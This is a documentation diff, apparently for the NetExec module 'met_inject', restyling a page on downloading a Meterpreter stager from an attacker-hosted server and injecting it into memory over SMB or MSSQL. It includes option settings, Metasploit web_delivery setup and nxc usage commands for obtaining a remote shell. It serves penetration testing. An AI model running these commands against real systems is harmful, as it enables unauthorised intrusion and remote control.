@@ -1,25 +1,33 @@
-# met_inject
+# `met_inject`
 
-`Admin-tier` · protocols: `smb`, `mssql` · category: Privilege Escalation
+> Downloads the Meterpreter stager and injects it into memory
 
-Downloads the Meterpreter stager and injects it into memory
+<p class="nxc-badges"><span class="nxc-badge nb-admin">Admin</span> <span class="nxc-badge nb-ph-execution">Execution</span> <span class="nxc-badge nb-cat">Privilege Escalation</span> <span class="nxc-badge nb-proto">smb</span> <span class="nxc-badge nb-proto">mssql</span></p>
 
-- **Phase:** `execution`
-- **Requires:** admin-cred, metasploit-listener
-- **Produces:** shell
+| | |
+|---|---|
+| **Access tier** | You have admin-level access |
+| **Phase** | :material-flash: Execution / shells |
+| **Protocols** | `smb`, `mssql` |
+| **Requires** | `admin-cred`, `metasploit-listener` |
+| **Produces** | <span class="nxc-badge nb-prod-hot">shell</span> |
 
-## Opsec
+!!! warning "Extra prerequisite"
 
-Downloads and injects a Meterpreter stager; high AV/EDR detection risk.
+    On top of the access tier above, this needs **a Metasploit handler**.
 
-## Notes
+!!! tip "When to use it"
 
-Gets a Meterpreter session without dropping a file to disk.
+    Gets a Meterpreter session without dropping a file to disk.
 
-## Module options
+!!! danger "Opsec — loud"
 
-```text
-SRVHOST     IP hosting of the stager server
+    Downloads and injects a Meterpreter stager; high AV/EDR detection risk.
+
+??? note "Module options (`-o KEY=value`)"
+
+    ```text
+    SRVHOST     IP hosting of the stager server
 SRVPORT     Stager port
 RAND        Random string given by metasploit (if using web_delivery)
 SSL         Stager server use https or http (default: https)
@@ -38,12 +46,26 @@ Web Delivery Method (exploit/multi/script/web_delivery):
         check compatabile payloads with `show payloads`
     Optional: SET URIPATH {custom}
     After running, copy the end of the URL printed (e.g. M5LemwmDHV) and set RAND to that, or whatever you set URIPATH to
-```
+    ```
 
-## Example
+## Usage
 
-```bash
-nxc smb <target> -u user -p pass -M met_inject
-```
+=== "smb"
 
-Source: `nxc/modules/met_inject.py` (76 lines)
+    ```bash
+    nxc smb <target> -u <user> -p <pass> -M met_inject
+    ```
+
+=== "mssql"
+
+    ```bash
+    nxc mssql <target> -u <user> -p <pass> -M met_inject
+    ```
+
+## See also
+
+[`smb` protocol](../protocols/smb.md) · [`mssql` protocol](../protocols/mssql.md) · [Methodology / kill-chain](../methodology/index.md)
+
+---
+
+<small>Source: `nxc/modules/met_inject.py` (76 lines)</small>
